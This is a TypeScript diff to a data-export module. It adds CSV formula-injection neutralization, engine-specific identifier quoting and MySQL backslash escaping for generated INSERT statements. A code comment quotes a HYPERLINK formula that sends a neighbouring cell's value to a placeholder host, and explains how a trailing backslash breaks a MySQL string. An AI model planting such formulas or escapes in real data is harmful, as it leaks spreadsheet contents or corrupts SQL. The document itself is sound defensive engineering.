@@ -6,7 +6,7 @@
 // pick silently, each format states what it does, and the CSV/TSV writers
 // take `nullAs` so the caller can choose to be explicit.
 
-import type { Cell, ColumnMeta } from './types';
+import type { Cell, ColumnMeta, Engine } from './types';
 
 export type ExportFormat = 'tsv' | 'csv' | 'json' | 'markdown' | 'insert';
 
@@ -18,6 +18,17 @@ export interface ExportOptions {
   nullAs?: string;
   /// Table name for INSERT output. Falls back to the columns' source table.
   table?: string;
+  /// Whose SQL the INSERT output is written in. MySQL reads a backslash in a
+  /// string as an escape and quotes names with backticks; Postgres and
+  /// SQLite do neither. Postgres when not given.
+  engine?: Engine;
+  /// Defuse csv cells a spreadsheet would run as a formula; see
+  /// spreadsheetSafe. Off unless asked for, and only ever applied to csv:
+  /// it is for a CSV FILE, which is opened by double-clicking it into a
+  /// spreadsheet. A clipboard copy is pasted somewhere the person chose,
+  /// often an editor or another query, and there a prefixed `'-x` is just
+  /// a corrupted value.
+  neutralizeFormulas?: boolean;
 }
 
 /// The renderer is sandboxed with no Node globals, so this module — which
@@ -37,6 +48,28 @@ function plain(value: Cell, nullAs: string): string {
   return String(value);
 }
 
+/// A cell a spreadsheet would read as a formula, made into text.
+///
+/// Excel, Numbers and Sheets all evaluate a cell that opens with `=`, `+`,
+/// `-` or `@` — and a tab or carriage return ahead of one of those, which
+/// they skip. A value in a database is whatever someone typed into a form,
+/// so `=HYPERLINK("https://acme.example/?"&A1, "click")` in a name column
+/// becomes a live link that sends the neighbouring cell somewhere when the
+/// export is opened. A leading apostrophe is the spreadsheets' own "this is
+/// text" mark. Numbers are left alone: `-5`, `+1,234.50` and `-.5e3` are
+/// not formulas, and prefixing every negative number would break the column
+/// it came from. The test for a number is strict, a whole-value match and
+/// finite once the thousands separators are gone, so `-1+cmd` is not one.
+export function spreadsheetSafe(text: string): string {
+  if (!/^[=+\-@\t\r]/.test(text)) return text;
+  if (STRICT_NUMBER.test(text) && Number.isFinite(Number(text.replace(/,/g, '')))) return text;
+  return `'${text}`;
+}
+
+/// A sign, digits (optionally grouped by commas in threes), an optional
+/// decimal part, an optional exponent. Nothing else, start to end.
+const STRICT_NUMBER = /^[-+]?(?:(?:\d{1,3}(?:,\d{3})+|\d+)(?:\.\d*)?|\.\d+)(?:[eE][-+]?\d+)?$/;
+
 /// RFC 4180: quote when the field contains a delimiter, a quote, or a
 /// newline, and escape quotes by doubling.
 function csvField(text: string, delimiter: string): string {
@@ -46,9 +79,20 @@ function csvField(text: string, delimiter: string): string {
   return text;
 }
 
-function sqlLiteral(value: Cell, column: ColumnMeta): string {
+/// A name, quoted the way this engine quotes names, with the quote doubled
+/// inside it. Source column names come from the catalog, and a catalog name
+/// can hold a space, a quote or a parenthesis as easily as a letter.
+export function quoteIdentifier(name: string, engine: Engine = 'postgres'): string {
+  if (engine === 'mysql') return `\`${name.replace(/`/g, '``')}\``;
+  return `"${name.replace(/"/g, '""')}"`;
+}
+
+export function sqlLiteral(value: Cell, column: ColumnMeta, engine: Engine = 'postgres'): string {
   if (value === null) return 'NULL';
   if (typeof value === 'object' && '__bin' in value) {
+    // X'…' is a bit string to Postgres, not bytea; '\x…' is bytea's own
+    // input form (standard strings, so the backslash is literal).
+    if (engine === 'postgres') return `'\\x${b64ToHex(value.b64)}'`;
     return `X'${b64ToHex(value.b64)}'`;
   }
   if (typeof value === 'boolean') return value ? 'TRUE' : 'FALSE';
@@ -60,7 +104,14 @@ function sqlLiteral(value: Cell, column: ColumnMeta): string {
   if (numeric && typeof value !== 'object' && /^-?\d+(\.\d+)?([eE][-+]?\d+)?$/.test(String(value))) {
     return String(value);
   }
-  return `'${String(value).replace(/'/g, "''")}'`;
+  // MySQL reads `\` inside a string as an escape, so a value ending in a
+  // backslash escapes the closing quote and everything after it in the
+  // file becomes part of the statement. Doubling backslashes there is what
+  // keeps the literal one literal. Postgres (standard_conforming_strings,
+  // the default since 9.1) and SQLite take a backslash as itself, and
+  // doubling it would change the data.
+  const text = engine === 'mysql' ? String(value).replace(/\\/g, '\\\\') : String(value);
+  return `'${text.replace(/'/g, "''")}'`;
 }
 
 export function formatRows(
@@ -69,20 +120,22 @@ export function formatRows(
   format: ExportFormat,
   options: ExportOptions = {},
 ): string {
-  const { headers = true, nullAs = '' } = options;
+  const { headers = true, nullAs = '', engine = 'postgres', neutralizeFormulas = false } = options;
 
   switch (format) {
     case 'tsv':
     case 'csv': {
       const delimiter = format === 'csv' ? ',' : '\t';
+      // Headers too: a column alias is as much user text as a value. TSV is
+      // the grid's clipboard format, so it is never touched.
+      const defuse = neutralizeFormulas && format === 'csv';
+      const field = (text: string) => csvField(defuse ? spreadsheetSafe(text) : text, delimiter);
       const lines: string[] = [];
       if (headers) {
-        lines.push(columns.map((c) => csvField(c.name, delimiter)).join(delimiter));
+        lines.push(columns.map((c) => field(c.name)).join(delimiter));
       }
       for (const row of rows) {
-        lines.push(
-          row.map((v) => csvField(plain(v, nullAs), delimiter)).join(delimiter),
-        );
+        lines.push(row.map((v) => field(plain(v, nullAs))).join(delimiter));
       }
       return lines.join('\n');
     }
@@ -129,12 +182,13 @@ export function formatRows(
       // The SOURCE column names, not the display names. `pw.id AS
       // panel_widget_id` must insert into `id`; there is no
       // `panel_widget_id` column on any table.
-      const names = columns.map((c) => c.sourceTable!.column).join(', ');
+      const names = columns.map((c) => quoteIdentifier(c.sourceTable!.column, engine)).join(', ');
+      const table = quoteIdentifier(target.table, engine);
       return rows
         .map(
           (row) =>
-            `insert into ${target.table} (${names}) values (${row
-              .map((v, i) => sqlLiteral(v, columns[i]))
+            `insert into ${table} (${names}) values (${row
+              .map((v, i) => sqlLiteral(v, columns[i], engine))
               .join(', ')});`,
         )
         .join('\n');
